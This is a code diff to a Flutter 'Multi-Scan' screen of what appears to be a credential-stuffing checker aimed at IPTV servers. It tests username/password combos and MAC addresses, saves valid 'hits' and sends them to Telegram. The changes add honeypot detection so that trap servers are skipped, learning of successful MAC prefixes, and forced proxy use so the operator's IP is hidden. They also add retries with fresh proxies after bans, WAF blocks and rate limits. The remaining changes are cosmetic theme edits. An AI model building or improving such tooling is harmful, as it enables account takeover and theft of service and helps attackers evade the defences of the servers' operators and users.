@@ -1,4 +1,4 @@
-// ignore_for_file: avoid_print
+﻿// ignore_for_file: avoid_print
 import 'dart:io';
 import 'package:flutter/material.dart';
 import 'package:flutter/services.dart';
@@ -12,6 +12,8 @@ import '../services/ai_manager.dart';
 import '../services/telegram_notifier.dart';
 import '../services/proxy_manager.dart';
 import '../services/notification_service.dart';
+import '../services/honeypot_service.dart';
+import '../services/mac_learning_service.dart';
 import 'player_screen.dart';
 import '../services/translations.dart';
 import '../utils/format_utils.dart';
@@ -112,7 +114,8 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
     try { WakelockPlus.enable(); } catch (_) {}
 
     // ① Priorité combos FR/BE — tester les identifiants localisés d'abord
-    final orderedCombos = ScannerService.prioritizeCombos(widget.combos);
+    var orderedCombos = ScannerService.prioritizeCombos(widget.combos);
+    orderedCombos = await MacLearningService.prioritizeCombos(orderedCombos);
 
     // ② Sonde tous les serveurs en parallèle (5 s max chacun), trie du plus réactif au moins
     final probeResults = await Future.wait(
@@ -123,6 +126,35 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
     final orderedServers = [...widget.servers]
       ..sort((a, b) => (_serverScores[b] ?? 0).compareTo(_serverScores[a] ?? 0));
     if (mounted) setState(() {});
+
+    // ③ PRE-FLIGHT HONEYPOT CHECK en parallèle sur tous les serveurs
+    // Les serveurs détectés honeypot sont écartés du scan (base persistante partagée).
+    final honeypotsDetected = <String>[];
+    await Future.wait(orderedServers.map((srv) async {
+      try {
+        final v = await HoneypotService.preflightCheck(srv)
+            .timeout(const Duration(seconds: 15), onTimeout: () =>
+                HoneypotVerdict(isHoneypot: false, confidence: 0,
+                    reason: 'Timeout pre-flight', testedMacs: 0, fakePasses: 0,
+                    tokensMatched: false, sampleTokens: []));
+        if (v.isHoneypot) honeypotsDetected.add(srv);
+      } catch (_) {}
+    }));
+    if (honeypotsDetected.isNotEmpty) {
+      orderedServers.removeWhere(honeypotsDetected.contains);
+      for (final hp in honeypotsDetected) {
+        _pushLog('--', 'HONEYPOT', 'honeypot', hp);
+      }
+      if (mounted) setState(() {});
+    }
+    if (orderedServers.isEmpty) {
+      setState(() => _isScanning = false);
+      try { WakelockPlus.disable(); } catch (_) {}
+      if (mounted) ScaffoldMessenger.of(context).showSnackBar(
+        const SnackBar(content: Text('Tous les serveurs sont des honeypots — scan annulé'),
+                       backgroundColor: Colors.redAccent));
+      return;
+    }
 
     NotificationService.updateScanProgress(tested: 0, total: _totalWork, hits: 0, cpm: 0);
 
@@ -150,7 +182,11 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
         if (mounted) setState(() => stat.tested = alreadyTested.length);
       }
 
+      int _idx = 0;
       for (final combo in orderedCombos) {
+        if (!_isScanning) break;
+        if (_idx > 0 && _idx % 50 == 0) await Future.delayed(Duration.zero);
+        _idx++;
         executor.scheduleTask(() async {
           if (!_isScanning) return;
           // Pause per-server
@@ -162,21 +198,51 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
           final normCombo = combo.trim().toLowerCase();
           if (stat.checkpoint.contains(normCombo)) return;
 
-          final proxyMap = widget.useProxies ? widget.proxyManager.getProxy() : null;
+          // Quand les proxys sont actifs, attendre qu'un proxy soit disponible
+          // plutôt que de retomber en connexion directe (IP exposée).
+          Map<String, String>? proxyMap;
+          if (widget.useProxies) {
+            proxyMap = widget.proxyManager.getProxy();
+            if (proxyMap == null) {
+              while (proxyMap == null && mounted && _isScanning) {
+                await Future.delayed(const Duration(seconds: 3));
+                proxyMap = widget.proxyManager.getProxy();
+              }
+              if (!mounted || !_isScanning) return;
+            }
+          }
           try {
-            final res = await _scanner.checkAccount(server, combo, 'auto', proxyMap);
+            var res = await _scanner.checkAccount(server, combo, 'auto', proxyMap);
+
+            // Retry sur T/O avec un proxy frais
+            if (res['reason'] == 'timeout_global' && ScannerService.macRetryCount > 1) {
+              Map<String, String>? retryProxy = widget.useProxies ? widget.proxyManager.getProxy() : proxyMap;
+              if (widget.useProxies && retryProxy == null) retryProxy = proxyMap;
+              try {
+                res = await _scanner.checkAccount(server, combo, 'auto', retryProxy);
+              } catch (_) {}
+            }
+
+            if (widget.useProxies && proxyMap != null) {
+              widget.proxyManager.reportSuccess(proxyMap['http'] ?? '');
+            }
+
             stat.checkpoint.add(normCombo);
             _saveCheckpoint(server, normCombo);
             if (mounted) setState(() {
               stat.tested++;
               final code = res['responseCode']?.toString() ?? '?';
               if (widget.useProxies && proxyMap != null &&
-                  (code.startsWith('429') || code.startsWith('503'))) {
+                  (code.startsWith('429') || code.startsWith('503') ||
+                   code == 'BAN_IP' || code == 'WAF' ||
+                   code.startsWith('403') || code.startsWith('502') || code.startsWith('520'))) {
                 widget.proxyManager.reportRateLimit(proxyMap['http'] ?? '');
               }
               if (res['valid'] == true) {
-                if (widget.useProxies && proxyMap != null) {
-                  widget.proxyManager.reportSuccess(proxyMap['http'] ?? '');
+                // Apprentissage MAC : mémoriser le préfixe pour les prochains scans
+                final macHit = (res['mac'] ?? '').toString();
+                if (res['type'] == 'mag' && macHit.isNotEmpty) {
+                  MacLearningService.recordHit(server, macHit);
                 }
                 stat.hits++;
                 final enriched = Map<String, dynamic>.from(res)..['_server'] = server;
@@ -215,6 +281,29 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
           } catch (_) {
             if (widget.useProxies && proxyMap != null) {
               widget.proxyManager.reportFailure(proxyMap['http'] ?? '');
+              // Retry avec un proxy frais
+              final retryProxy = widget.proxyManager.getProxy();
+              if (retryProxy != null) {
+                try {
+                  final res2 = await _scanner.checkAccount(server, combo, 'auto', retryProxy);
+                  stat.checkpoint.add(normCombo);
+                  _saveCheckpoint(server, normCombo);
+                  if (mounted) setState(() {
+                    stat.tested++;
+                    if (res2['valid'] == true) {
+                      stat.hits++;
+                      final enriched = Map<String, dynamic>.from(res2)..['_server'] = server;
+                      _allHits.add(enriched); _saveHit(enriched);
+                      _pushLog(combo, res2['responseCode'] ?? '?', 'hit', server);
+                      widget.telegram.notifyHit(enriched);
+                      _hitPlayer.play(AssetSource('hit.wav')).catchError((_) {});
+                    } else {
+                      _pushLog(combo, res2['responseCode'] ?? '?', 'invalid', server);
+                    }
+                  });
+                  return;
+                } catch (_) {}
+              }
             }
             if (mounted) setState(() { stat.tested++; stat.errors++; });
           }
@@ -363,12 +452,12 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
         appBar: AppBar(
           backgroundColor: const Color(0xFF0D1A2A),
           title: Row(children: [
-            const Icon(Icons.blur_on, color: Colors.cyanAccent, size: 18),
-            const SizedBox(width: 6),
-            const Text('Multi-Scan', style: TextStyle(color: Colors.cyanAccent, fontWeight: FontWeight.bold)),
+            Icon(Icons.blur_on, color: Theme.of(context).colorScheme.primary, size: 18),
+            SizedBox(width: 6),
+            Text('Multi-Scan', style: TextStyle(color: Theme.of(context).colorScheme.primary, fontWeight: FontWeight.bold)),
             const SizedBox(width: 10),
             if (_isScanning)
-              const SizedBox(width: 10, height: 10, child: CircularProgressIndicator(strokeWidth: 1.5, color: Colors.cyanAccent)),
+              SizedBox(width: 10, height: 10, child: CircularProgressIndicator(strokeWidth: 1.5, color: Theme.of(context).colorScheme.primary)),
           ]),
           actions: [
             if (_allHits.isNotEmpty) ...[
@@ -398,7 +487,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
             padding: const EdgeInsets.symmetric(horizontal: 12, vertical: 8),
             child: Column(children: [
               Row(children: [
-                _statBox('TESTED', '$tested / $total', Colors.cyanAccent),
+                _statBox('TESTED', '$tested / $total', Theme.of(context).colorScheme.primary),
                 _statBox('HITS', '$_totalHits', Colors.greenAccent),
                 _statBox('CPM', '$_cpm', Colors.orange),
                 _statBox('ETA', eta, Colors.white70),
@@ -409,7 +498,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
                 ClipRRect(
                   borderRadius: BorderRadius.circular(6),
                   child: LinearProgressIndicator(value: progress, minHeight: 14,
-                      backgroundColor: Colors.grey[900], color: Colors.cyanAccent),
+                      backgroundColor: Colors.grey[900], color: Theme.of(context).colorScheme.primary),
                 ),
                 Text('${(progress * 100).round()}%  •  ${_fmtDuration(elapsed)}',
                     style: const TextStyle(color: Colors.white, fontSize: 10, fontWeight: FontWeight.bold)),
@@ -486,7 +575,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
             borderRadius: BorderRadius.circular(8),
             border: Border.all(
               color: stat.hits > 0 ? Colors.greenAccent.withValues(alpha: 0.4)
-                  : stat.done ? Colors.white12 : Colors.cyanAccent.withValues(alpha: 0.2),
+                  : stat.done ? Colors.white12 : Theme.of(context).colorScheme.primary.withValues(alpha: 0.2),
               width: 0.7,
             ),
           ),
@@ -498,7 +587,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
                 decoration: BoxDecoration(
                   shape: BoxShape.circle,
                   color: stat.done ? Colors.grey
-                      : stat.tested > 0 ? Colors.cyanAccent
+                      : stat.tested > 0 ? Theme.of(context).colorScheme.primary
                       : Colors.white24,
                 ),
               ),
@@ -580,7 +669,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
                 value: prog,
                 minHeight: 4,
                 backgroundColor: Colors.grey[900],
-                color: stat.hits > 0 ? Colors.greenAccent : Colors.cyanAccent,
+                color: stat.hits > 0 ? Colors.greenAccent : Theme.of(context).colorScheme.primary,
               ),
             ),
             const SizedBox(height: 3),
@@ -591,7 +680,7 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
                 Text('${stat.errors} err', style: const TextStyle(color: Colors.amber, fontSize: 9)),
               const SizedBox(width: 6),
               Text(stat.done ? 'FINI' : '${(prog * 100).round()}%',
-                  style: TextStyle(color: stat.done ? Colors.white38 : Colors.cyanAccent, fontSize: 9, fontWeight: FontWeight.bold)),
+                  style: TextStyle(color: stat.done ? Colors.white38 : Theme.of(context).colorScheme.primary, fontSize: 9, fontWeight: FontWeight.bold)),
             ]),
           ]),
         );
@@ -670,9 +759,9 @@ class _MultiDashboardScreenState extends State<MultiDashboardScreen>
               ),
               const SizedBox(width: 6),
               Container(
-                padding: const EdgeInsets.symmetric(horizontal: 5, vertical: 1),
-                decoration: BoxDecoration(color: Colors.cyanAccent.withValues(alpha: 0.1), borderRadius: BorderRadius.circular(3)),
-                child: Text(domain, style: const TextStyle(color: Colors.cyanAccent, fontSize: 9)),
+                padding: EdgeInsets.symmetric(horizontal: 5, vertical: 1),
+                decoration: BoxDecoration(color: Theme.of(context).colorScheme.primary.withValues(alpha: 0.1), borderRadius: BorderRadius.circular(3)),
+                child: Text(domain, style: TextStyle(color: Theme.of(context).colorScheme.primary, fontSize: 9)),
               ),
               const Spacer(),
               GestureDetector(
